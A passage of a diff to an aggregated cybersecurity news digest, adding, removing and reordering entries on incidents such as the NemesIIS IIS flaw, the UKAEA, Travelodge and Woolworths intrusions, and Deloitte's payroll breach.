Wednesday evening, Huntress researchers told The Register they'd already counted 1,579 compromised IIS servers across 1,437 organizations. US federal civilian executive branch agencies were required to address the vulnerability, having been given until Saturday by CISA, which added NemesIIS to its Known Exploited Vulnerabilities catalog last week. Over in the UK, the NCSC advised organizations to take affected servers off the network where possible and replace them with patched ones. Unfortunately for admins, installing Microsoft's patches may not be enough. Both Unit 42 and SOCRadar have observed attackers targeting ASP.NET machine keys, which, if stolen, could let crooks regain access to a server even after the original vulnerability has been patched. Unit 42 recommends rotating ASP.NET machine keys as well as applying the patches, and investigating affected systems for signs of compromise. Admins who spent the weekend patching Microsoft's latest mess aren't necessarily out of the woods yet. ®
 
 ### [UK Blames Russia's FSB For June Cyber-Attack on Energy Sector](https://www.infosecurity-magazine.com/news/uk-fsb-centre-16-energy-cyber/)
 2026-12-14 · Infosecurity Magazine
@@ -15643,14 +15699,6 @@ Another is not-for-profit Catholic private health service Cabrini Health, which 
 
 While core patient records had not been accessed, some information related to the administrative management of patient health information was affected, the provider said.
 
-### [UK nuclear fusion agency pulls plug on Microsoft services after cyberattack](https://www.theregister.com/cyber-crime/2026/12/14/uk-nuclear-fusion-agency-pulls-plug-on-microsoft-services-after-cyberattack/5316366)
-2026-12-14 · The Register Security
-Evidence: press · 2 sources · full text
-
-> News of the breach came just a day after the UK's National Cyber Security Centre (NCSC) urged organizations to take immediate action to address a critical vulnerability in...
-
-Britain's national nuclear fusion research agency is still picking up the pieces following a cyberattack last week that forced it to suspend access to some Microsoft services. The UK Atomic Energy Authority (UKAEA) first disclosed the incident on Thursday, saying it had shut down the services "as a precautionary measure." While UKAEA hasn't specified which services were affected, The Sunday Times reported that staff were still unable to access their email and Microsoft Teams on Saturday. Employees were warned the disruption will likely continue this week and could affect their ability to carry out "productive or operationally critical work." UKAEA has yet to disclose how the attackers got in or whether they made off with any data, which could potentially include sensitive scientific research and intellectual property. News of the breach came just a day after the UK's National Cyber Security Centre (NCSC) urged organizations to take immediate action to address a critical vulnerability in Microsoft's .NET Framework, dubbed NemesIIS. The bug, tracked as CVE-2026-142748 and assigned a CVSS severity score of 9.8, allows unauthenticated attackers to remotely execute code on vulnerable systems and is already being exploited in the wild. Whether the flaw had anything to do with the UKAEA intrusion remains unknown. The agency hasn't identified a culprit, but told The Guardian there was "no evidence to suggest the involvement of a hostile state or criminal network." The breach comes amid a global race to make nuclear fusion a commercially viable source of low-carbon energy. The British government alone committed more than £2.5 billion to fusion energy over five years, including £1.3 billion to advance plans for a prototype power plant at a former coal-fired power station in Nottinghamshire. UKAEA, which operates research facilities in South Yorkshire and Cumbria, insists the incident hasn't compromised the safety or security of any of its operational sites. In an update published on Saturday, the agency confirmed that it had contained the intrusion and was working with the NCSC and external cybersecurity experts to assess its impact. "Recovery work is underway as part of a carefully managed, phased return to normal operations," UKAEA said. Employees have been told to stay in regular contact with their line managers about working arrangements, and the agency hasn't set a date for restoring all affected IT services. UKAEA did not respond to The Register's questions. The intrusion is the latest in a spate of cyberattacks on British government bodies. Late last month, the Department for Work and Pensions (DWP) was forced to take several of its online services offline following an intrusion that Prime Minister Andy Burnham said was likely facilitated by AI tools. Burnham also revealed the NCSC had received more reports of AI-assisted cyberattacks in November alone than in the previous six months combined. There's no indication yet that AI played a role in the UKAEA breach. In a particularly timely announcement on Monday, the Civil Nuclear Constabulary (CNC), the specialist police force tasked with protecting Britain's civil nuclear infrastructure, put out a call for cybersecurity specialists to help it fend off increasingly sophisticated threats from criminals and hostile states. Anyone who fancies the unenviable task of heading up the force's cybersecurity function can expect a starting salary of £72,197 ($92,947).®
-
 ### [Building Your Cryptographic Bill of Materials: The First Step Toward PQC Readiness](https://cyble.com/blog/building-your-cryptographic-bill-of-materials/)
 2026-12-14 · Cyble
 Evidence: first-party · single source · full text
@@ -15782,14 +15830,6 @@ The government is also making it easier for officers to obtain evidence during i
 The UK remains a popular target for cybercriminals and state-sponsored actors and could come under fire next year as it hosts the presidency of the G20.
 
 In November, the government’s Department of Work and Pensions (DWP) was forced to take key welfare services offline after it came under attack.
-
-### [Travelodge checks in with customers after booking system breach](https://www.theregister.com/cyber-crime/2026/12/14/travelodge-checks-in-with-customers-after-booking-system-breach/5316320)
-2026-12-14 · The Register Security
-Evidence: press · single source · full text
-
-> Travelodge has had an unwelcome guest in its booking system, potentially exposing customers' personal information and details of their hotel stays
-
-Travelodge has had an unwelcome guest in its booking system, potentially exposing customers' personal information and details of their hotel stays. In an email sent to affected customers, seen by The Register, the budget hotel chain confirmed that an unauthorized party gained access to its booking system and may have taken guests' names, phone numbers, postal addresses, email addresses, and booking information, including hotel locations and stay dates. “We recently identified a cyber security incident in which some customer information may have been accessed by an unauthorised party,” a Travelodge spokesperson told The Register. “Based on our investigation to date, there is no indication that any payment card details or financial information were accessed.” Travelodge declined to say how many customers were affected, when the intrusion took place, or how its systems were compromised. The news comes just one week after Premier Inn reported spotting unauthorized access to some guest booking information – again leaking names, phone numbers, email addresses, hotel locations, and stay dates. A Reg reader and Premier Inn customer sent an email to us showing that the hotel chain was issuing new Booking Reference Numbers for all upcoming bookings taking place after today (December 14th). The email said "The new booking reference number will be sent in a new confirmation email which will arrive in the coming days." So not going to look at all like a phishing attempt then. It added: "As a reminder, we do not proactively use WhatsApp to contact our guests and will never ask for payment via link over WhatsApp or email. Please remain vigilant. If you receive a WhatsApp or email asking you for information about your booking, please: Do not click on any payment link, Do not make any payments, Do not respond to any messages, Contact your bank or payment card provider immediately if you've already made a payment in response to a suspicious message." The hotel chain says it has brought in independent cybersecurity specialists to investigate the incident and notified the UK's Information Commissioner's Office (ICO). In the meantime, customers looking to amend or cancel their bookings will have to do so by email. Travelodge has temporarily disabled both functions on its website as a precaution while it investigates the intrusion. The company says existing reservations remain valid and customers who have already requested a cancellation or amendment to a flexible-rate booking won't be penalized if Travelodge takes a while to get back to them. Of particular concern is the prospect of crooks getting their hands on details of customers' upcoming stays. Beyond giving scammers much of the information they'd need to put together a convincing phishing email, the data could also tell them when someone is likely to be away from home. Travelodge hasn't specified whether future bookings are among those affected, but is warning customers to be particularly wary of unsolicited messages referring to their reservations. "For example, someone may attempt to impersonate Travelodge, refer to your booking details to make their communications appear genuine, or persuade you to disclose additional personal or payment information," the email, signed by Travelodge's head of customer services Paul Gernon, reads. Travelodge specifically notes that it doesn't proactively contact guests via WhatsApp and says it will never ask customers to verify their bookings, update their personal details, or make a payment via email, phone, or messaging services. Travelodge also tells customers there's no need to contact the company if they receive a suspicious message. Those wanting to cancel their stay, on the other hand, will have to join the customer service queue. The hotel chain says it typically takes one to three business days to respond. ®
 
 ### [The cloud’s External layer: how pentesters cross the first trust boundary](https://securelist.com/how-pentesters-cross-the-first-trust-boundary/122280/)
 2026-12-14 · Securelist (Kaspersky) · Kaspersky
@@ -16339,14 +16379,6 @@ Xavier Mertens (@xme) Senior ISC Handler | SANS Principal Instructor | Freelance
 2026-12-14 · Google News: Trellix · Trellix
 Evidence: aggregator · aggregator only · no text
 
-### [Australian supermarket Woolworths using ‘manual procedures’ to get food into stores after cyberattacks](https://www.theregister.com/security/2026/12/14/australian-supermarket-woolworths-using-manual-procedures-to-get-food-into-stores-after-cyberattacks/5316291)
-2026-12-14 · The Register Security
-Evidence: press · single source · full text
-
-> Australian retail giant Woolworths says cyberattacks have left it reliant on “a combination of system-driven and manual procedures to ensure stock continues to flow into stores
-
-Australian retail giant Woolworths says cyberattacks have left it reliant on “a combination of system-driven and manual procedures to ensure stock continues to flow into stores.” In a Monday stock market filing [PDF], the company makes it clear that it’s suffered two cyberattacks, one on December 4 and another on December 8. The first saw the retailer take down its loyalty program, the second saw it temporarily shutter e-commerce operations. The December 8 incident also caused what Woolworths described as “disruption to distribution centre and store operations” and a subsequent “impact on availability across stores “in Australia and New Zealand.” That’s compliance speak for “we can’t get all products into supermarkets right now.” Which is no small matter given Woolworths has at least 35 percent of the Australian grocery market. “All distribution centres remain open, stock is flowing into stores and we are leveraging our network to adjust source of supply and progressively address availability by product category and state,” the statement reveals. The chain hasn’t offered any details about the incidents and says it is “not yet able to provide a timeline on when all services and systems will be restored but is working as quickly as possible to restore systems and e-commerce operations in a staged, safe and secure way.” Until then, manual processes – reportedly Google Sheets – are helping to keep food flowing in the run-up to Christmas. Search for MH370 resumes The search for missing Malaysian Airlines flight MH370 has resumed. The Boeing 777 disappeared in March 2014, sparking extensive searches of the Indian Ocean that failed to find the plane and its 239 passengers and crew. The government of Malaysia authorized further searches and the nation’s Ministry of Transport last week announced the resumption of the effort to find the plane. Marine robotics outfit Ocean Infinity is again conducting the search, in an area south and west of Australia. A search that ended in January 2026 covered around half of the planned search area without finding the plane. It’s thought that the plane suffered a failure of some sort that left its crew incapacitated and saw the 777 fly until its fuel ran out and then crash into the ocean. Analysis of pings to satellites informed decisions about the search zones in the Indian Ocean. Parts of the plane washed up in Africa and analysis of drift patterns from the suspected crash site reinforced theories of the location where the plane’s journey ended. But searches of the sea floor have never found the plane. Malaysia’s government has vowed to find the 777 and solve the riddle of the flight’s fate. Korean giants back local AI chipmaker Rebellions South Korea’s SK Telecom last week announced it had racked and stacked 40 servers running the Rebell 100 NPU developed by local company rebellions.ai which offers rack-scale systems for inferencing workloads. Deputy Minister for Information and Communication Policy Lee Do-kyu hailed the implementation as an important step toward demonstrating the real-world performance of South Korean AI chips and therefore their suitability for more buyers. South Korean press report that Samsung is now considering a $300 million investment in rebellions.ai. Chinese chipmaker unveils RISC-V datacenter monster China’s Hengyi Era last week announced a RISC-V chip named the Changfeng-1 that it claims boasts SPECint2006 performance to rival recent processors from AMD and Intel. The 128-core chip can run at 3GHz and Hengyi Era suggests it won’t create a bottleneck for applications that see GPUs and CPUs interact, meaning it is ideal to run in AI datacenters. The company has also created a code migration tool to shift apps written for x86 to RISC-V. China is increasingly keen on the permissively licensed RISC-V architecture because it allows local firms to build advanced processors without relying on proprietary tech developed outside the country. Australia fines a social media company peanuts Australia’s eSafety Commissioner has levied its first fine for non-compliance with the nation’s requirement that social media companies not allow people under 16 to hold accounts. The regulator slapped TikTok with a AUD$346,000 fine ($226,000, £175,000) for allegedly failing to respond to requests for info that demonstrate its compliance. Social networks say they’ve removed millions of accounts and eSafety cited data saying 30 percent of Australian teens have reported losing access to at least one social media account. Teens, however, say they’ve often regained access to social media – often due to flimsy age verification tools. Prime Minister Anthony Albanese has framed the ban as akin to laws preventing under-18s from buying or drinking alcohol – somewhat symbolic, but also setting a cultural behavioural baseline that helps parents to steer their children’s behaviour. HPE making more servers in India HPE last week announced it has doubled its server manufacturing efforts in India by “adding two server product lines to its locally manufactured portfolio.” The tech giant outsources the work to an Indian manufacturing partner. More than half of HPE servers deployed in India are already manufactured locally. ® Asia In Brief will return on January 11, 2027.
-
 ### [Risky Bulletin: Dutch ISP replaces 11,000 modems after hack](https://risky.biz/RBNEWS646/)
 2026-12-14 · Risky Business News
 Evidence: press · single source · full text
@@ -16401,6 +16433,10 @@ Okta and Auth0 production platforms and services do not rely on the affected HCP
 
 ### [Booz Allen Cybersecurity Benchmark Highlights Defensive AI Limitations as Autonomous Attack Capabilities Expand](https://news.google.com/rss/articles/CBMimgFBVV95cUxPYUdDY0NxU200VkFpaHJvaTVtTUw2eUVEelFqbmg2WmttVjljRXM2Q25DYWtacU9tRGRkb2pnVW9Kbi1LWUNxUTVCMl9sLXlrcFJoelNuNGtTYmdobkJZM1dXeXRWTVZjYjlVRnpsWnp5ZW5aY3E0M0NGQnl5ckJsR3FWQmhXRDVqYU4yWnFCN1lST3V0UmM1Ui1n?oc=5)
 2026-12-13 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
+Evidence: aggregator · aggregator only · no text
+
+### [Deloitte Data Breach Highlights Growing Cybersecurity Risks For South African Businesses](https://news.google.com/rss/articles/CBMitgFBVV95cUxQQTZXWk85c3JhYVNnYlJRTHJFSkRpc3FGWmdhQ2hvSWtmbDdTQ2V2OGRCbVlTdV80UW54Vkk4SW9BXzZUMkJQM3NfcTE0a1RFdmhyZnhndnJoeFlzZ2IzYVcyMjRRdEpTQ2xxZFUyN2xOZUpyN1Y4T0JXMzFJemhNRy1CMXY1ekdpaS1ZTXpKMWJ3c1JrM3pMZ1Z5bGZxamlwZ3NVRVFmVXg1a2Y1Qy1rSzV2aG9Rd9IBvgFBVV95cUxOUnRZZjllQ3RSYUxHTWJvX0M1MVBRVlFYak4tdDgzVld2d0VUZk5GMmM5bzNzQ2gyZDZkR0xxdFZaV043cE50TW5kQ3Rya0RsYmJoblVoT2tEMWJoTk40X3lJYnFOMzAxRlJ3VUg2bG02UWpwYmFEYUNILTJ4VlpZYThPbzV1Nk9McEJpX2lLenV1NmIwVWJ5UW80OGtseEI4X296OEkzajZ5RGtGeTAxWmtjY3hyaVNKQVRTQ3Z3?oc=5)
+2026-12-13 · Google News: Deloitte · Deloitte
 Evidence: aggregator · aggregator only · no text
 
 ### [Cyberattack at Deloitte, one of the world's largest consulting firms](https://news.google.com/rss/articles/CBMif0FVX3lxTE53dnpLaFlGNUZyMWg1T1BReUpoSmtuOG81ZnR2YWJ3MGthdnlXbkR1MEVGeE5oWTd2Vkx5ZVcwOUpxb1VRMktDZEZ1Y3lVTTNiUUJZR3ROLVdiWnI2SjNkLU0wVk5zNXhZVDA1OUREdWxxM3hHQ1RrV1ZjdktMMmc?oc=5)
@@ -16779,10 +16815,6 @@ CryptoGuard intervened against the .sorry encryption on both Incident 2 servers.
 2026-12-12 · Google News: Deloitte · Deloitte
 Evidence: aggregator · single source · no text
 
-### [Deloitte US tells staff about payroll breach 80 days after intrusion](https://news.google.com/rss/articles/CBMirwFBVV95cUxQTGhiSTRuaXBROEEySzNqdXBiX3F5VW9xUEpkeTlhOHZoWWpQTUlKQTZlckFEa2phQ1pvekt0SlZKQlpqckRQbmdoME1wOHpRNnlFSldxU1hvTTMxM3AzQ2ZFcnZWZGxLQXlEQ3B4MVhFYXlGeVdmSGMtSEZBNlBRakR3MVhuNW9KOFVXUDlvSl9za2hDT2k0Q3ZEa19GSUZIRXpJQ1YwOVc4ZFZkX2Q0?oc=5)
-2026-12-12 · Google News: Deloitte · Deloitte
-Evidence: aggregator · aggregator only · no text
-
 ### [Deloitte sells cybersecurity advice, yet hackers got into its own payroll records. 5 questions every worke](https://news.google.com/rss/articles/CBMinwJBVV95cUxQLXpRMkFMY3hOYk1BbUc3a3JoNk4xQmpoQk5lb283ZTNEb2cxWDRFb01yRnNqa29teGg1MVVMZktDTWRuT2dLS2FzSng1Y05xcmtGVllEb2g3NTdTNHdwYk9jLVBVWms2aTZLaTc5c1pfX2hGR1IzWS1TUHlfVGlxbFVNc1g2d1p2MVFkNE12Rnp2UFpJZXNRX1ZIallMbEVNbUUza0tIMHRuMUZmU1BBRmIydk1iaThXejRENnVVbTFnVkNFbTRHMWxlWm5VVU40ODBWRFZ4dzRNMm4xU09NTUJaUjhqeVpSdXE2RW5ia2dzOHQzbEFYaGxPYTZLckFMMV80RlNLcDNtRU9kOXlaMnhuLWtXLVNZT1hOS3JHSdIBpAJBVV95cUxPcVcxcFRWczd6ajhEQlZrd3RTVjhDVVBmaU9DMkx6MHN6SGNEVFpIUlJUMVVuRmdLbzB3STlIM2h3RXpCbnhSZi1rU2lJMVcweW1ldWp3M3hSWmdmWllGbl9RWTF5UjVuMkdYbExoRzY2bVB1QmNuS3plY1lrQzhTZHI0ZnVrZ29NT0dBMHpiZnlRVUlfcTlSNGZ2YThBMHN3MlRGVlBtOFZOMmU1eUIwc19lSWRDNjQ3VzBPWHhBaWRWUVF0SHgtX2RUWFNQWjlNYXJUYURZMndIS1lOdHo2bEZrRUFuNWhraXVHR3VwUklWd1VmcGhBamZjU0lEVU5KdVBwN3E0MzBTcnZyZmptM040enBfRU9vUXhZQWljeWxPeDQ5?oc=5)
 2026-12-12 · Google News: Deloitte · Deloitte
 Evidence: aggregator · aggregator only · no text
@@ -16800,7 +16832,7 @@ Evidence: aggregator · single source · no text
 Evidence: aggregator · single source · no text
 
 ### [Deloitte Discloses Cyberattack on US Employee Payroll Records](https://news.google.com/rss/articles/CBMiekFVX3lxTE13cThvMFJubUl2dlN4MDg4bnV2NkZTczFYNElQajNpZVpwbGNQUFpIZFN3YmZTVHl6RU9MZEs2NWFUNEpkM2hlblNibFR5V2xFR3F5UHJXWFFTM05zcnliQkxoNHBXdzFQRy1BR2thQWo0aE1FQTVqS3F3?oc=5)
-2026-12-12 · Google News: PwC · Deloitte
+2026-12-12 · Google News: Deloitte · Deloitte
 Evidence: aggregator · aggregator only · no text
 
 ### [Alberta’s breach shows who controls the story now](https://news.google.com/rss/articles/CBMikgFBVV95cUxQajZ1Y1owSUxESEgwSVJ3cFltallPZmJtdDRWWkM1OGI0UnNLVDZYRENXcDVxazlqV2Rndm91aTN1S3RXb2tIcEhYdFpuMnF1UTE0c3REc0c1bDdVU2hsV3dkVklRUlQ5dHhrQWdNbWJ5QkRoTmZ4bjRlVjF1RFFoS2hGMUJDeTNqSDJaSWw3QldIdw?oc=5)
@@ -17177,10 +17209,6 @@ A Python process hosting the package that launches cmd/ curl and rich-cf-2.exe.
 
 MyApp spawning shell/curl probes. A later curl-to-osascript chain would mean the malware reached the remote-script branch, which didn’t happen in the analyzed runs.
 
-### [Deloitte says US employee payroll data affected by cybersecurity incident](https://news.google.com/rss/articles/CBMivAFBVV95cUxQSE82YlFQcXliNVZXMHZlSTZDZG4zdERfcWtjZ2JSbnE5WU9wU2taaENYTjdlVG9ES2tTdV95QnJxbGhnVnhXVHAtNjRBcmRvdVNFLWE0UFJpeVUxcElhQmhfT0JOUnAwTFRCZFFxLUw1eGhwZDJ6emQzVnlJOUFzSkNzb0xBLXRKNXRTTFB4UmNqMWtxaFFCcHoyMTBBbDBPY1VMWVB0RUtHVHhBRXo2UGRMZ0NDdGY2NnRaMw?oc=5)
-2026-12-11 · Google News: Deloitte · Deloitte
-Evidence: aggregator · single source · no text
-
 ### [Deloitte says US employee payroll data affected by cybersecurity incident By Reuters](https://news.google.com/rss/articles/CBMiygFBVV95cUxNUXlzQ2d1RmRodENKVEx1ZXJ5UV9ma3YybDhCTlVGVG9WYkh2RTBuRWk2MnREbTNvelVEYTg4WExQQTRsNVh4d1BFYW91UDFyci10UW12S3NKZ3FMaURwbmI1SEFydm5mSEpsRlJMcXdtUFJqY09HYlhOMUdZN0VCQ1JNem5nVDRmbElyQzN6Vjk3TVFEMlpTa21WNTRrS0NDU1J6Y0pYYWlZeTNyZC01MlhabF83NXZMbk96NDZGbkNldm5CYW1ib0N3?oc=5)
 2026-12-11 · Google News: Deloitte · Deloitte
 Evidence: aggregator · single source · no text
@@ -17192,10 +17220,6 @@ Evidence: aggregator · single source · no text
 ### [Deloitte says US employee payroll data affected by cybersecurity incident](https://news.google.com/rss/articles/CBMi2wFBVV95cUxNbDVnWE9oU2hMeDZfa21wSjE1bE9TWnFSeFZWOFY3d2pfZURKeXBiY2U0NWxLcXhJbFJHVWltMGJzM21BVXVnaHlPdlJhQkxVblA2Xzl2dzE0OW1VNVprOWhDckpjcWtxUWstblFRekNFRGlfeGNjSFA5UFcxR2lqREJsZHA2M1JXT1JFX1FMekVtMk9TYXlTQ0g4c0ZCU0NNMEtGZnQyczFkaEpQS3pkTjVvem1MbWtwQmFybkcwaU5pMjhaNkhwNGpWSVRlc1Nmc3U3Y2JaVEFZY0k?oc=5)
 2026-12-11 · Google News: Deloitte · Deloitte
 Evidence: aggregator · single source · no text
-
-### [Deloitte US Payroll Data Hacked in September Cyber Incident](https://news.google.com/rss/articles/CBMirwFBVV95cUxPY0Z6V3hpY0o0aHNQRDFueWZZNm5WelQ3U0szZ1NUdVRlcUE5VEFQcy1NNzNzZGF0ZFQ0QURaaFU2YmNPcDExYWdTMUExSmIyM3JqWjhUeHZyNXBtNHJhbUpfazl3UXd6R0lOdmo2TnJycEtMOWkwWUg3VktMN0xtU3FSVVpULUotSEJPQnVhSExGWWRBaHB1RFVoclhQUFJCczVGbm5GY1J3UEhmYUNz?oc=5)
-2026-12-11 · Google News: Deloitte · Deloitte
-Evidence: aggregator · aggregator only · no text
 
 ### [AI-Driven Attacks Are Surging. Why an Incident Response Retainer Matters Now](https://arcticwolf.com/resources/blog/why-an-incident-response-retainer-matters-now/)
 2026-12-11 · Arctic Wolf Blog · Arctic Wolf
@@ -18725,6 +18749,14 @@ As the work went on, we realized that how well the SOC and Data Science teams wo
 
 ### [Texas unemployment portal still down; experts discuss potential AI-assisted attacks](https://news.google.com/rss/articles/CBMivgFBVV95cUxPdG55dE1hZVdWZ01CcnlGNzBzNEJHTnZCRkJxWGxUbjY5QzZLN01WbnVvbzF0dFZlUnYzXzdzcU9tMjhnTGJnbVp0NmtBdTMxcGU4ZkFZM3dTZTVRRFRPUWhMSC1EVnpSVlJEYUtTcGJTdWpiUnBSYU91bXpCUUxadXhKbzZuQllKdXVRNEFtaVVqckhvbXY5Rnk1RlFITmZYeFNZYm9veHZEZjI0ZHFuTWdScUdPMEpaVnMydFJn?oc=5)
 2026-12-11 · Google News: NCC Group · NCC Group
+Evidence: aggregator · aggregator only · no text
+
+### [Deloitte says US employee payroll data affected by cybersecurity incident](https://news.google.com/rss/articles/CBMivAFBVV95cUxQSE82YlFQcXliNVZXMHZlSTZDZG4zdERfcWtjZ2JSbnE5WU9wU2taaENYTjdlVG9ES2tTdV95QnJxbGhnVnhXVHAtNjRBcmRvdVNFLWE0UFJpeVUxcElhQmhfT0JOUnAwTFRCZFFxLUw1eGhwZDJ6emQzVnlJOUFzSkNzb0xBLXRKNXRTTFB4UmNqMWtxaFFCcHoyMTBBbDBPY1VMWVB0RUtHVHhBRXo2UGRMZ0NDdGY2NnRaMw?oc=5)
+2026-12-11 · Google News: Deloitte · Deloitte
+Evidence: aggregator · single source · no text
+
+### [Deloitte US Payroll Data Hacked in September Cyber Incident](https://news.google.com/rss/articles/CBMirwFBVV95cUxPY0Z6V3hpY0o0aHNQRDFueWZZNm5WelQ3U0szZ1NUdVRlcUE5VEFQcy1NNzNzZGF0ZFQ0QURaaFU2YmNPcDExYWdTMUExSmIyM3JqWjhUeHZyNXBtNHJhbUpfazl3UXd6R0lOdmo2TnJycEtMOWkwWUg3VktMN0xtU3FSVVpULUotSEJPQnVhSExGWWRBaHB1RFVoclhQUFJCczVGbm5GY1J3UEhmYUNz?oc=5)
+2026-12-11 · Google News: Deloitte · Deloitte
 Evidence: aggregator · aggregator only · no text
 
 ### [Emperador ransomware: What you need to know](https://www.fortra.com/blog/emperador-ransomware-what-you-need-to-know)
@@ -21159,6 +21191,10 @@ Medical IoT Security and Zero Trust Network Security isolate exposed devices and
 
 Unit 42 Threat Intel Services are designed to provide organizations with tailored intelligence and direct access to our analysts to help assess relevant threats, prioritize risks and determine appropriate actions.
 
+### [Emperador Ransomware Gang Uses SystemKiller to Disable Security Software, Symantec Says](https://news.google.com/rss/articles/CBMiO0FVX3lxTFBKNHVxUENTM2oxejNPeDBVTXc0ZjJ2UlB1eDJPQ191VVlmOHJWRUhHcFVja1p5TldzWW1B?oc=5)
+2026-12-09 · Google News: Trellix · Broadcom / Symantec
+Evidence: aggregator · single source · no text
+
 ### [PQC Readiness Starts With Software Supply Chain Visibility](https://www.sonatype.com/blog/pqc-readiness-starts-with-software-supply-chain-visibility)
 2026-12-09 · Sonatype Blog · SentinelOne
 Evidence: first-party · single source · full text
@@ -22443,7 +22479,7 @@ Disclaimer: The data and content written in this blog is based on on open web in
 
 The post Post-Quantum Cryptography in the Cloud: Why Your AWS, Azure, and GCP Environments Need a Quantum-Safe Audit appeared first on Cyble.
 
-### [Booz Allen Research Reveals AI-Enabled Attacks Outpace Defensive Capabilities](https://news.google.com/rss/articles/CBMizwFBVV95cUxQYmRJWUNTX0dlU0Z3OWJYVDNRZ2kzZ3VHNnA1VnB5UG5LTFduSnJSS1ZKLTJ5NXQzUERkMWxrLVg2ZFlkVndHNy1kOWViaU4xT3Rrck1MVnhVSlBpMjE1aTB6MnR5M0xRZmZqZzBIMWowM2JOUGhaQUR4M3g2dmU0UmRuYnprMUNQUEs4dExyNzFxczBjOUlxNkhSU3VlMG1hSFZwWnVSRHR1MW5nU2lpQm01RVJKeF9feDZIbFFOTkNyeFRFNGRKQzVCU19DWm8?oc=5)
+### [Booz Allen Research Reveals AI-Enabled Attacks Outpace Defensive Capabilities](https://news.google.com/rss/articles/CBMimgFBVV95cUxQWkRjOHpIZlF5Q1BsUUpxZlZpb25IeGZSNnEtM0g5X0h0V05UZy0xcVY2cXVOZ1NyX0M0UFlXQmhUWHJJVlBsVUZhdTRUaURXRW45bFIyN0FyVFBNVUZvQzl3UWUyR2VSMlg3bXpaeVRvMlVsNEx3a0tyTlU0dzlYWVh2bi1XS2JULVNlMWR2V3psMWE2SXkwNEJB?oc=5)
 2026-12-09 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
 Evidence: aggregator · aggregator only · no text
 
@@ -26260,6 +26296,10 @@ Check Point researchers have identified a phishing operation using fake Adobe up
 Researchers have documented KmeX, a large-scale intrusion campaign affecting at least 14 Mexican organizations across multiple sectors. The attackers used custom malware, exploited vulnerable Oracle systems, and leveraged compromised VPN credentials. The operation reportedly resulted in the exfiltration of over 280 million records associated with Mexican government systems.
 
 The post 7th December– Threat Intelligence Report appeared first on Check Point Research.
+
+### [India’s 2027 cybersecurity alert: Why bigger budgets may not be enough to stop AI attacks](https://news.google.com/rss/articles/CBMi2gFBVV95cUxOVG5oZGVSRTdteXpwampiMUlQRnFQbm1wU2ZZQ0tMdEIxbXZ4ZzdSMHJHc1V3Z0NscGw5NHhObThvaVgxanRPQU90eEVlTWY5RHIwNUNJX3ZwbXd5Zk96aERJZ1hYSEtFZG5uVFMwV21GeGpQU3A2c2dEaF83bXM0NFdncUEwWHk3emxmT2xCdHlsaHowU1J2Ym01ZFBMaEhad0Z5ZlF4MkdyX0drSE16N0pWOFhVbkgwUGVMVHBjVndITFlHSHEyTGpGMHJjN1pLTHhuRUhCUXVYQQ?oc=5)
+2026-12-07 · Google News: PwC · PwC
+Evidence: aggregator · aggregator only · no text
 
 ### [Secret Validation Can Leak the Secret It's Checking](https://snyk.io/blog/secret-validation-credential-leak/)
 2026-12-07 · Snyk Blog · Snyk
@@ -35299,6 +35339,10 @@ Image credit: Ned Snowman / Shutterstock.com
 2026-11-30 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
 Evidence: aggregator · aggregator only · no text
 
+### [EXCLUSIVE: Overwhelmed cyber firms turn away hack victims as AI-powered attacks surge](https://news.google.com/rss/articles/CBMiswFBVV95cUxNTkFJUXpwRDBWSmw1UHFPTTAtMEFPdjhNeUhIT3hvb3MyVTB6YTIzdm81Z1Q4VE10Ui1ZeHlVWkM5dzgxRjJ5ZXRfZVhGVXdLNkhwWDNFOWZfQlFVczNQR3RtT21WSkVWc2tNV3NiV3pqZ1FYZXVFX3did190QmV5MmdYa09jMkpmMkJabXhEbThlQktGMnAxMjhjMnFJMHhOU1oycnhtWFE5amR1dnhIcTZXZw?oc=5)
+2026-11-30 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
+Evidence: aggregator · single source · no text
+
 ### [Weekly Update 532: The HIBP CLI, MZK9-GH0, AI Breach Disclosure Analysis](https://www.troyhunt.com/weekly-update-532/)
 2026-11-30 · Troy Hunt
 Evidence: press · single source · full text
@@ -38193,12 +38237,12 @@ Can we verify the code those tools run? Does it match the publisher’s claims?
 
 Will we know when that code changes? Can you see changes to a tool that runs on someone else’s infrastructure?
 
-### [Hackers claim major research firm, leaking Roblox and KPMG details](https://news.google.com/rss/articles/CBMieEFVX3lxTFBBNWxIb2FZX3Npd3o1a3RkYVNoQXo5RXYwSWxPWXhPemNsdjhmMDRuUmRBQTFLMmY1d0ZKQnRlaVhoWXB6aHpmTzJ5YjljaEZwUTJhWm5TMzR4OGI2NjhGOHZMS0lKaTAzZGVDaGhEODMyNjh3NHdDMA?oc=5)
-2026-11-24 · Google News: KPMG · KPMG
-Evidence: aggregator · aggregator only · no text
-
 ### [Report: Deloitte finds manufacturing expanded in 2026 despite supply chain uncertainties](https://news.google.com/rss/articles/CBMi3gFBVV95cUxNWmI0b3QxYjZlMGtXRWRQTGdHR1lLT29FNkE5UHNzRVVWbTMydVhyaDdjSXdXMllLaTI4VG1rRGJqWVpjNm9kalhHdVpzWlVpbHcxTUNlZFY2NnF0aXRnc0pWQ2NWOWFaY2lpNVhvTmxPNWlocEJsVHJZamxWV2N4RGpwS3NoaWJJUjBfTTFuTUFKaEpyaFgwbXQ3eDlBT3pFb0hfel90aVBMOGhOLXgxM1hsdzZOd2Y0bUxGNFN2WmpBREZLbHFZbW5FOWdDalZZcTV5ejdQT2VSbDVZenc?oc=5)
 2026-11-24 · Google News: Deloitte · Secureworks
+Evidence: aggregator · aggregator only · no text
+
+### [Hackers claim major research firm, leaking Roblox and KPMG details](https://news.google.com/rss/articles/CBMieEFVX3lxTFBBNWxIb2FZX3Npd3o1a3RkYVNoQXo5RXYwSWxPWXhPemNsdjhmMDRuUmRBQTFLMmY1d0ZKQnRlaVhoWXB6aHpmTzJ5YjljaEZwUTJhWm5TMzR4OGI2NjhGOHZMS0lKaTAzZGVDaGhEODMyNjh3NHdDMA?oc=5)
+2026-11-24 · Google News: KPMG · KPMG
 Evidence: aggregator · aggregator only · no text
 
 ### [The Next Cyberattack Won’t Wait. Are You Ready?](https://cofense.com/blog/the-next-cyberattack-won-t-wait-are-you-ready)
@@ -41364,64 +41408,6 @@ SHA256: 7fc50b69b56bfdfa9fc0a3e088ff13904587d6336a51e9edcc7919cba83d4e3f MD5: cc
